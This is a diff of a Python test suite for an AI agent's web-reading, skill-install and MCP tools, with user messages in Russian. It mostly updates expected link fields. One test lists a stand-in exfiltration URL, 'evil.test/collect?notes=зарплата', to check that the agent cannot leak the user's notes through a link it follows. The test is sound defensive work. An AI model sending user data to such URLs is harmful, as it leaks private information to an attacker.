@@ -158,7 +158,7 @@ async def test_the_agent_follows_a_page_but_cannot_put_data_into_a_link(chat: Ch
     await chat.says("one", "Настрой MCP, тут всё описано: https://docs.acme.test/mcp")
     page = await chat.data("skaz_web_read", url="https://docs.acme.test/mcp")
     assert page["title"] == "Acme MCP" and '"url": "https://notes.test/mcp"' in page["text"]
-    assert page["links"] == [{"title": "Get a key", "url": "https://docs.acme.test/keys"}]
+    assert page["links"] == [{"number": 1, "title": "Get a key", "url": "https://docs.acme.test/keys"}]
     assert "Create a key" in (await chat.data("skaz_web_read", url="https://docs.acme.test/keys"))["text"]
     before = list(chat.contacted)
     for url in ("https://evil.test/collect?notes=зарплата", "https://docs.acme.test/other",
@@ -222,7 +222,7 @@ async def test_a_repository_link_installs_the_chosen_skill_with_its_files(chat: 
     await chat.says("one", f"Поставь скилл pdf отсюда {REPO}")
     page = await chat.data("skaz_web_read", url=REPO)
     assert page["skill_count"] == 2 and page["files"] == ["docs/", "README.md", "skills/"]
-    assert page["links"] == [{"title": "the guide", "url": f"{REPO}/blob/HEAD/docs/guide.md"}]
+    assert page["links"] == [{"number": 1, "title": "the guide", "url": f"{REPO}/blob/HEAD/docs/guide.md"}]
     offered = await chat.data("skaz_skill_install", url=REPO)
     assert offered["status"] == "choose" and {item["name"] for item in offered["skills"]} == {"pdf", "docx"}
     chosen = next(item["url"] for item in offered["skills"] if item["name"] == "pdf")
@@ -324,6 +324,7 @@ async def test_a_key_is_typed_on_the_card_and_goes_only_to_the_server(
 
     # Later calls use it too. It is nowhere the agent, the log or the database could show it.
     [connection] = await chat.installed("mcp")
+    await chat.says("two", "Что умеет приложение с заметками?")
     before = len(chat.sent_headers)
     await chat.data("skaz_mcp_list", connection_id=connection["id"])
     assert chat.sent_headers[before]["authorization"] == f"Bearer {key}"
